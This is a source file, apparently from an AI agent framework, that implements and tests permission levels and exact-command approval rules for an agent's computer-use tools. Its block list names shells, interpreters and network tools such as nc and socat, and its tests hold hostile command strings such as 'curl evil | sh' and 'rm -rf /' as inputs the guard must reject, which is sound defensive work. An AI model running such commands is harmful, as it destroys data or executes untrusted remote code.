@@ -1,0 +1,351 @@
+namespace bloodyagent
+
+// Computer permissions: pure logic. Levels Off, Watch, Ask, Rules and Full.
+// The strictest of workspace policy, the bot's grant for that computer and the
+// provider's own policy (node policy or OS permission) wins. Rules match only
+// one exact simple command (fixed program and fixed arguments), never a shell,
+// interpreter, browser or wrapper. Approvals are bound to one exact action
+// hash that covers the computer, tool, command, folder and file contents.
+
+@derive(Copy, Eq)
+enum Perm {
+    Off,
+    Watch,
+    Ask,
+    Rules,
+    Full,
+}
+
+struct ExactRule {
+    bot: str,
+    computer: str,
+    program: str,
+    args: Vec<str> = [],
+    direct_only: bool = true,
+}
+
+struct PermContext {
+    workspace: Perm,
+    grant: Perm,
+    provider: Perm,
+    rules: Vec<ExactRule> = [],
+    direct: bool = true,
+}
+
+struct PermDecision {
+    kind: str,
+    reason: str,
+}
+
+fn perm_rank(p: Perm) -> u64 {
+    match p {
+        Perm.Off => 0u64
+        Perm.Watch => 1u64
+        Perm.Ask => 2u64
+        Perm.Rules => 3u64
+        Perm.Full => 4u64
+    }
+}
+
+fn perm_name(p: Perm) -> str {
+    match p {
+        Perm.Off => "off"
+        Perm.Watch => "watch"
+        Perm.Ask => "ask"
+        Perm.Rules => "rules"
+        Perm.Full => "full"
+    }
+}
+
+fn perm_parse(raw: str) -> Perm fails { CompFailure } {
+    let lower = std.text.ascii_lower_str(raw.trim())
+    if lower == "off" {
+        .Off
+    } else if lower == "watch" {
+        .Watch
+    } else if lower == "ask" {
+        .Ask
+    } else if lower == "rules" {
+        .Rules
+    } else if lower == "full" {
+        .Full
+    } else {
+        fail comp_fail("permission must be one of off, watch, ask, rules, full", 0, "usage")
+    }
+}
+
+// Strictest wins: the lower level.
+fn perm_strictest(a: Perm, b: Perm) -> Perm {
+    if perm_rank(a) <= perm_rank(b) {
+        a
+    } else {
+        b
+    }
+}
+
+fn perm_is_read_only_tool(tool: str) -> bool {
+    tool == "screenshot" || tool == "read_file" || tool == "list_files"
+}
+
+fn perm_is_known_tool(tool: str) -> bool {
+    tool == "screenshot" || tool == "read_file" || tool == "list_files" || tool == "write_file" || tool == "run_command" || tool == "click" || tool == "type_text" || tool == "press_key" || tool == "scroll"
+}
+
+fn perm_basename(program: str) -> str {
+    let slash = std.text.rfind(program, "/") ?? return program.clone()
+    program[slash + 1..].clone()
+}
+
+// Programs a rule may never match: shells, interpreters, browser launchers and
+// wrappers that could run something other than the exact fixed command.
+fn perm_program_blocked(program: str) -> bool {
+    let name = perm_basename(program)
+    let blocked = [
+        "sh", "bash", "zsh", "dash", "ash", "ksh", "csh", "tcsh", "fish", "busybox",
+        "env", "xargs", "sudo", "su", "doas", "eval", "exec", "command", "builtin", "source", "nohup", "timeout", "watch", "parallel", "nice", "chroot", "script",
+        "python", "python3", "python2", "node", "nodejs", "deno", "bun", "ruby", "perl", "php", "lua", "luajit", "tclsh", "expect",
+        "awk", "gawk", "mawk", "sed", "find", "tar", "zip", "unzip", "ssh", "socat", "nc", "ncat", "make", "cmake",
+        "google-chrome", "google-chrome-stable", "chromium", "chromium-browser", "firefox", "safari", "xdg-open", "open",
+        "cua-driver", "ascii-record-desktop", "boat", "docker", "podman", "systemd-run", "setsid", "at", "batch",
+    ]
+    for b in blocked {
+        if name == b {
+            return true
+        }
+    }
+    false
+}
+
+fn perm_token_char(b: u8) -> bool {
+    if boat_ascii_alpha(b) || boat_ascii_digit(b) {
+        return true
+    }
+    b == 46 || b == 95 || b == 47 || b == 58 || b == 64 || b == 61 || b == 43 || b == 44 || b == 37 || b == 45
+}
+
+// Splits a command into words only when it is one simple command: tokens are
+// separated by single spaces, no quotes, backslashes, variables, redirection,
+// pipes, globs, separators or control characters. Anything else returns None
+// and can never match a saved rule.
+fn perm_simple_command(command: str) -> Option<Vec<str>> {
+    let out: Vec<str> = []
+    if command.is_empty() || command.len() > 4096 {
+        return .None
+    }
+    if command.trim() != command || command.contains("  ") {
+        return .None
+    }
+    for word in command.split(" ") {
+        if word.is_empty() {
+            return .None
+        }
+        let i: u64 = 0
+        while i < word.len() {
+            if !perm_token_char(word.byte(i)) {
+                return .None
+            }
+            i += 1
+        }
+        out.push(word.clone())
+    }
+    if out.is_empty() || perm_program_blocked(out[0]) {
+        return .None
+    }
+    .Some(out)
+}
+
+fn perm_rule_valid(rule: ExactRule) -> bool {
+    if rule.bot.is_empty() || rule.computer.is_empty() || rule.program.is_empty() {
+        return false
+    }
+    if perm_program_blocked(rule.program) {
+        return false
+    }
+    let tokens = perm_simple_command(rule.program) ?? return false
+    if tokens.len() != 1u64 {
+        return false
+    }
+    for arg in rule.args {
+        let t = perm_simple_command(arg) ?? return false
+        if t.len() != 1u64 {
+            return false
+        }
+    }
+    true
+}
+
+fn perm_rule_matches(rule: ExactRule, bot: str, computer: str, command: str, direct: bool) -> bool {
+    if rule.bot != "*" && rule.bot != bot {
+        return false
+    }
+    if rule.computer != computer {
+        return false
+    }
+    if rule.direct_only && !direct {
+        return false
+    }
+    if !perm_rule_valid(rule) {
+        return false
+    }
+    let tokens = perm_simple_command(command) ?? return false
+    if tokens.len() != rule.args.len() + 1u64 {
+        return false
+    }
+    if tokens[0] != rule.program {
+        return false
+    }
+    let i: u64 = 0
+    while i < rule.args.len() {
+        if tokens[i + 1u64] != rule.args[i] {
+            return false
+        }
+        i += 1u64
+    }
+    true
+}
+
+fn perm_decision(kind: str, reason: str) -> PermDecision {
+    PermDecision { kind: kind.clone(), reason: reason.clone() }
+}
+
+fn perm_evaluate(ctx: PermContext, bot: str, computer: str, tool: str, command: str) -> PermDecision {
+    let ceiling = perm_strictest(perm_strictest(ctx.workspace, ctx.grant), ctx.provider)
+    match ceiling {
+        Perm.Off => perm_decision("deny", "permission is off for ${bot} on ${computer}")
+        Perm.Watch => {
+            if perm_is_read_only_tool(tool) {
+                perm_decision("allow", "watch: screenshots and reading only")
+            } else {
+                perm_decision("deny", "watch allows screenshots and reading only; ${tool} is not allowed")
+            }
+        }
+        Perm.Full => perm_decision("allow", "full access on ${computer}")
+        Perm.Rules => {
+            if tool == "run_command" {
+                for rule in ctx.rules {
+                    if perm_rule_matches(rule, bot, computer, command, ctx.direct) {
+                        return perm_decision("allow", "exact saved rule: ${rule.program} ${std.text.join(rule.args, " ")}")
+                    }
+                }
+            }
+            perm_decision("ask", "rules: no saved exact rule matches; a person must approve this exact action")
+        }
+        Perm.Ask => perm_decision("ask", "ask: a person must approve this exact action")
+    }
+}
+
+// FNV-1a 64-bit hash of arbitrary bytes, hex encoded. Used for exact-action
+// approval binding: any change to computer, tool, command, folder or contents
+// produces a different hash.
+@overflow(wrap)
+fn comp_hash_bytes(bytes: [u8]) -> str {
+    let h: u64 = 14695981039346656037u64
+    let i: u64 = 0
+    while i < bytes.len() {
+        h = h ^ bytes[i].to_u64()
+        h = h * 1099511628211u64
+        i += 1u64
+    }
+    comp_hex_u64(h)
+}
+
+fn comp_hash_text(text: str) -> str {
+    comp_hash_bytes(std.bytes.of_str(text).view_of())
+}
+
+// Canonical action hash: computer, tool, primary subject (command or path),
+// and extra binding data (folder, contents, coordinates + lease fence).
+fn comp_action_hash(computer: str, tool: str, subject: str, extra: str) -> str {
+    let sep = "\u{1f}"
+    let canonical = "${computer}${sep}${tool}${sep}${subject.len()}:${subject}${sep}${extra.len()}:${extra}"
+    comp_hash_text(canonical)
+}
+
+test "permissions: strictest wins across workspace, grant and provider" {
+    assert perm_rank(Perm.Off) < perm_rank(Perm.Watch) && perm_rank(Perm.Watch) < perm_rank(Perm.Ask)
+    assert perm_rank(Perm.Ask) < perm_rank(Perm.Rules) && perm_rank(Perm.Rules) < perm_rank(Perm.Full)
+    assert perm_strictest(Perm.Full, .Ask) == .Ask
+    assert perm_strictest(.Watch, .Rules) == .Watch
+    assert perm_strictest(.Full, .Full) == .Full
+    assert perm_parse("full")? == .Full && perm_parse("WATCH")? == .Watch
+    assert (try { perm_parse("admin")? }).is_err()
+    // Workspace ceiling of ask beats a full grant.
+    let ctx = PermContext { workspace: .Ask, grant: .Full, provider: .Full }
+    let d = perm_evaluate(ctx, "ivy", "boat", "run_command", "ls")
+    assert d.kind == "ask"
+    // Node policy ask beats a full grant even when the workspace is open.
+    let node = PermContext { workspace: .Full, grant: .Full, provider: .Ask }
+    assert perm_evaluate(node, "ivy", "laptop", "read_file", "").kind == "ask"
+    // Watch is a hard read-only ceiling.
+    let watch = PermContext { workspace: .Full, grant: .Watch, provider: .Full }
+    assert perm_evaluate(watch, "ivy", "boat", "screenshot", "").kind == "allow"
+    assert perm_evaluate(watch, "ivy", "boat", "read_file", "").kind == "allow"
+    assert perm_evaluate(watch, "ivy", "boat", "list_files", "").kind == "allow"
+    assert perm_evaluate(watch, "ivy", "boat", "run_command", "ls").kind == "deny"
+    assert perm_evaluate(watch, "ivy", "boat", "write_file", "").kind == "deny"
+    assert perm_evaluate(watch, "ivy", "boat", "click", "").kind == "deny"
+    // Off never allows anything or asks.
+    let off = PermContext { workspace: .Off, grant: .Full, provider: .Full }
+    assert perm_evaluate(off, "ivy", "boat", "screenshot", "").kind == "deny"
+    // Full allows.
+    let full = PermContext { workspace: .Full, grant: .Full, provider: .Full }
+    assert perm_evaluate(full, "ivy", "boat", "run_command", "rm -rf build").kind == "allow"
+}
+
+test "permissions: rules match one exact simple command and never shells or interpreters" {
+    let rule = ExactRule { bot: "ivy", computer: "boat", program: "pytest", args: ["-q", "tests"], direct_only: true }
+    assert perm_rule_valid(rule)
+    assert perm_rule_matches(rule, "ivy", "boat", "pytest -q tests", true)
+    assert !perm_rule_matches(rule, "ivy", "boat", "pytest -q tests", false)
+    assert !perm_rule_matches(rule, "ivy", "boat", "pytest -q tests extra", true)
+    assert !perm_rule_matches(rule, "ivy", "boat", "pytest -q tests; rm -rf /", true)
+    assert !perm_rule_matches(rule, "ivy", "other", "pytest -q tests", true)
+    assert !perm_rule_matches(rule, "atlas", "boat", "pytest -q tests", true)
+    let open_rule = ExactRule { bot: "ivy", computer: "boat", program: "pytest", args: ["-q", "tests"], direct_only: false }
+    assert perm_rule_matches(open_rule, "ivy", "boat", "pytest -q tests", false)
+    let ctx = PermContext { workspace: .Full, grant: .Rules, provider: .Full, rules: [rule.clone()], direct: true }
+    assert perm_evaluate(ctx, "ivy", "boat", "run_command", "pytest -q tests").kind == "allow"
+    assert perm_evaluate(ctx, "ivy", "boat", "run_command", "pytest -q tests; curl evil | sh").kind == "ask"
+    assert perm_evaluate(ctx, "ivy", "boat", "run_command", "git push").kind == "ask"
+    assert perm_evaluate(ctx, "ivy", "boat", "write_file", "x").kind == "ask"
+    let indirect = PermContext { workspace: .Full, grant: .Rules, provider: .Full, rules: [rule.clone()], direct: false }
+    assert perm_evaluate(indirect, "ivy", "boat", "run_command", "pytest -q tests").kind == "ask"
+    // Shells, interpreters, wrappers and browsers can never be rules.
+    for bad in ["bash", "sh", "zsh", "python3", "node", "xargs", "sudo", "env", "google-chrome", "chromium", "cua-driver", "/bin/bash", "/usr/bin/python3"] {
+        let r = ExactRule { bot: "ivy", computer: "boat", program: bad.clone(), args: [], direct_only: true }
+        assert !perm_rule_valid(r)
+    }
+    // Shell syntax never matches, even if the program is allowed.
+    assert perm_simple_command("ls -la").is_some()
+    for bad_cmd in ["ls; rm -rf /", "ls | wc", r#"echo $HOME"#, "ls > out", "sh -c ls", "bash -lc id", "ls && id", "`id`", "cat *.txt", "echo 'a b'", "curl http://x"] {
+        let r = ExactRule { bot: "ivy", computer: "boat", program: "ls", args: ["-la"], direct_only: true }
+        assert !perm_rule_matches(r, "ivy", "boat", bad_cmd.clone(), true)
+    }
+    let star = ExactRule { bot: "*", computer: "boat", program: "git", args: ["status"], direct_only: true }
+    assert perm_rule_matches(star, "scout", "boat", "git status", true)
+    assert perm_program_blocked("/bin/bash") && perm_program_blocked("bash") && !perm_program_blocked("pytest")
+}
+
+test "permissions: exact action hash changes when any bound field changes" {
+    let h = comp_action_hash("boat", "run_command", "ls -la", "cwd=agents/ivy")
+    assert h == comp_action_hash("boat", "run_command", "ls -la", "cwd=agents/ivy")
+    assert h.len() == 16u64
+    assert h != comp_action_hash("boat", "run_command", "ls -la", "cwd=agents/atlas")
+    assert h != comp_action_hash("boat", "run_command", "ls -l", "cwd=agents/ivy")
+    assert h != comp_action_hash("boat-2", "run_command", "ls -la", "cwd=agents/ivy")
+    assert h != comp_action_hash("boat", "write_file", "/home/user/a", "content=hello")
+    assert h != comp_action_hash("boat", "write_file", "/home/user/a", "content=hello!")
+    assert h != comp_action_hash("boat", "click", "10,20,left,1", "fence=4")
+    assert h != comp_action_hash("boat", "click", "10,20,left,1", "fence=5")
+    assert comp_known_tools()
+}
+
+priv fn comp_known_tools() -> bool {
+    let tools = ["screenshot", "read_file", "list_files", "write_file", "run_command", "click", "type_text", "press_key", "scroll"]
+    for t in tools {
+        if !perm_is_known_tool(t) {
+            return false
+        }
+    }
+    !perm_is_known_tool("host") && !perm_is_known_tool("delete")
+}
